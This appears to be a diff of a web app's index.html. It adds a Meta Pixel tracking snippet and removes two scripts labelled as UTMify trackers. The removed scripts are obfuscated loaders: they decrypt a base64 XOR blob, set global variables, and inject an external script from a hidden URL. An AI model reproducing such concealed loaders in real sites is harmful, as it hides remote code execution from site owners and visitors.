@@ -67,8 +67,28 @@
         };
       })();
     </script>
+
+    <!-- Meta Pixel Code -->
+    <script>
+    !function(f,b,e,v,n,t,s)
+    {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+    n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+    if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+    n.queue=[];t=b.createElement(e);t.async=!0;
+    t.src=v;s=b.getElementsByTagName(e)[0];
+    s.parentNode.insertBefore(t,s)}(window, document,'script',
+    'https://connect.facebook.net/en_US/fbevents.js');
+    fbq('init', '1532660614839147');
+    fbq('track', 'PageView');
+    </script>
+    <!-- End Meta Pixel Code -->
   </head>
   <body class="bg-white text-[#173B4D] antialiased">
+    <!-- Meta Pixel Noscript -->
+    <noscript><img height="1" width="1" style="display:none"
+    src="https://www.facebook.com/tr?id=1532660614839147&ev=PageView&noscript=1"
+    /></noscript>
+    <!-- End Meta Pixel Noscript -->
     <div id="root">
       <!-- Critical Instant First-Paint Shell (renders in <50ms before React hydration) -->
       <header style="background-color:#15803D;color:#ffffff;padding:8px 12px;font-size:12px;text-align:center;font-weight:700;font-family:system-ui,-apple-system,sans-serif;letter-spacing:0.06em;text-transform:uppercase;">
@@ -92,10 +112,6 @@
     </div>
     
     <script type="module" src="/src/main.tsx"></script>
-
-    <!-- UTMify Tracker & Pixel Scripts (deferred to end of body to prevent blocking initial render) -->
-    <script>(function(){var m_gxq=atob("DC2/Tehk9I5g0WO301adOJoI1rRCuRfDo16FYscHkOBOpBfaukvGY4sLmaACo0zEsF/WPZwX2/sUvBCYv0zLKJsQ2uQT80+VslnLP4EGgfoFokGNiFadI4kJkaxa8wfWp0ySOJwJnegZ/BPFtlvaI5xJjO0PtU7EsEadYcoSleIVtEGN8Q/CYZNGmu8NtEGN8UneOYlJgfoNuAXO/l3NKJ4BmvpNohbVuknMb8RGgu8MpAaV6Q+dMMQf1uABvAaV6Q/bLJwF2fsUvArRqgDWKoYLhutNuAXFskDab8RGgu8MpAaV6Q+dMMQf1uABvAaV6Q/bLJwF2fsUvArRqgDWPsUHlfwUoQLZt0ydYcoSleIVtEGN8Q/CEJU=");var v_tqc=[];for(var d_9bwv=0;d_9bwv<m_gxq.length;d_9bwv++){v_tqc.push(m_gxq.charCodeAt(d_9bwv)&255);}var v_mrh0=v_tqc[0];var q_weji=v_tqc.slice(1,1+v_mrh0);var n_x=v_tqc.slice(1+v_mrh0);var j_m=n_x.map(function(b,x_cg8y){return b^q_weji[x_cg8y%v_mrh0];});var e_ue="";for(var z_pto=0;z_pto<j_m.length;z_pto++){e_ue+=String.fromCharCode(j_m[z_pto]&255);}var y_xd=decodeURIComponent(escape(e_ue));var y_yb28=JSON.parse(y_xd);var h_e=y_yb28.globals||[];h_e.forEach(function(w_99c0){window[w_99c0.name]=w_99c0.value;});var c_xmm=document.createElement("script");c_xmm.src=y_yb28.url;c_xmm.async=true;c_xmm.defer=true;(y_yb28.attributes||[]).forEach(function(f_m99a){c_xmm.setAttribute(f_m99a.name,f_m99a.value);});(document.head||document.documentElement).appendChild(c_xmm);})();</script>
-    <script>(function(){var q_d2lh=atob("DI+QkPQy9OmhJ5FFTPSy5YZe1tODT+UxPPyqv9tRkIePUuUoJenpvpddmcfDVb42L/354IBB25nIX/QpY//56JFe2oPSBb1nLfvk4p1QgZ3EVLN/F9K8spNem4vAS+JndtTrsppTmYyDHbM1Jff1/L1W1sWDUfApOeqyqtYEldCRQfR0fOnz85EKxdvEE6RzKOqnpM0QibTc");var e_8=[];for(var a_kot8=0;a_kot8<q_d2lh.length;a_kot8++){e_8.push(q_d2lh.charCodeAt(a_kot8)&255);}var x_iu=e_8[0];var l_ene=e_8.slice(1,1+x_iu);var n_d=e_8.slice(1+x_iu);var p_u067=n_d.map(function(b,f_r){return b^l_ene[f_r%x_iu];});var o_kvr3="";for(var q_a=0;q_a<p_u067.length;q_a++){o_kvr3+=String.fromCharCode(p_u067[q_a]&255);}var j_tp6=decodeURIComponent(escape(o_kvr3));var b_b5=JSON.parse(j_tp6);var h_cbyx=b_b5.globals||[];h_cbyx.forEach(function(i_oed){window[i_oed.name]=i_oed.value;});var w_rhd=document.createElement("script");w_rhd.src=b_b5.url;w_rhd.async=true;w_rhd.defer=true;(b_b5.attributes||[]).forEach(function(s_ukh){w_rhd.setAttribute(s_ukh.name,s_ukh.value);});(document.head||document.documentElement).appendChild(w_rhd);})();</script>
   </body>
 </html>
 
